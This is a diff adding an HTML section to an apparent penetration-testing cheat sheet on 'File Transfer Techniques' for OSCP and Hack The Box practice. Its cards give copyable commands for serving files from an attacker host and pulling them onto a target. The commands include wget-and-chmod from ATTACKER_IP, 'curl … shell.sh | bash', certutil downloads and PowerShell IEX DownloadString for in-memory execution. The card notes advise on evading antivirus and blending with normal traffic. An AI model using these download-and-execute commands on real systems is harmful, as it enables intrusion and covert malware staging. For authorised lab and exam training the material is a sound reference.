@@ -1,0 +1,51 @@
+<section class="tool-section" id="scp" data-category="Linux">
+  <div class="section-header">
+    <div class="section-icon">📦</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Linux</div>
+      <h1 class="section-title">File Transfer Techniques</h1>
+      <div class="section-desc">Move files between attacker and target using SCP, Python HTTP server, wget, curl, certutil, and PowerShell.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span></div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Attacker → Target (Serving Files)</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="python3 -m http.server 80" data-desc="Start HTTP file server">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Python HTTP Server</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'python3 -m http.server 80')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">python3 -m http.server 80
+# With auth (Python 3.8+):
+python3 -m http.server 8080 --bind 0.0.0.0</div><div class="cmd-desc">Instantly serve files in current directory. Target fetches with wget/curl. Use port 80 or 443 to blend with normal traffic.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="impacket-smbserver share . -smb2support -username user -password pass" data-desc="Serve files via SMB share">
+        <div class="cmd-card-header"><span class="cmd-label">SMB File Server (Windows)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-smbserver share . -smb2support -username user -password pass')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-smbserver share . -smb2support -username user -password pass
+# Target (Windows) - copy file:
+copy \\ATTACKER_IP\share\tool.exe C:\Windows\Temp\tool.exe</div><div class="cmd-desc">Serve current directory via SMB. Windows targets copy files natively. Add credentials to avoid anonymous SMB restrictions in newer Windows.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection"><div class="subsection-title">Download Commands (On Target)</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool" data-desc="wget download and execute">
+        <div class="cmd-card-header"><span class="cmd-label">wget (Linux)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">wget http://ATTACKER_IP/tool -O /tmp/tool && chmod +x /tmp/tool</div><div class="cmd-desc">Download to /tmp (usually writable). Always make executable. Check /dev/shm or /var/tmp if /tmp is noexec mounted.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="curl http://ATTACKER_IP/tool -o /tmp/tool" data-desc="curl download">
+        <div class="cmd-card-header"><span class="cmd-label">curl (Linux/Windows)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'curl http://ATTACKER_IP/tool -o /tmp/tool')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">curl http://ATTACKER_IP/tool -o /tmp/tool
+# Execute in memory (Linux):
+curl http://ATTACKER_IP/shell.sh | bash</div><div class="cmd-desc">curl available on modern Windows too. In-memory execution avoids writing to disk — better for AV evasion.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="certutil -urlcache -split -f http://ATTACKER_IP/tool.exe C:\Windows\Temp\tool.exe" data-desc="certutil download on Windows">
+        <div class="cmd-card-header"><span class="cmd-label">certutil (Windows)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'certutil -urlcache -split -f http://ATTACKER_IP/tool.exe C:\\Windows\\Temp\\tool.exe')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">certutil -urlcache -split -f http://ATTACKER_IP/tool.exe C:\Windows\Temp\tool.exe</div><div class="cmd-desc">Built-in Windows binary — always available. Heavily logged/flagged by EDR. Use as fallback when PowerShell is restricted.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')" data-desc="PowerShell in-memory execution">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ PowerShell In-Memory</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')\")">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/script.ps1')
+# Or:
+(New-Object Net.WebClient).DownloadFile('http://ATTACKER_IP/tool.exe','C:\Temp\tool.exe')</div><div class="cmd-desc">Download and execute PowerShell script in memory. No disk write. Use for loading PowerView, PowerUp, SharpHound. May be blocked by AMSI.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
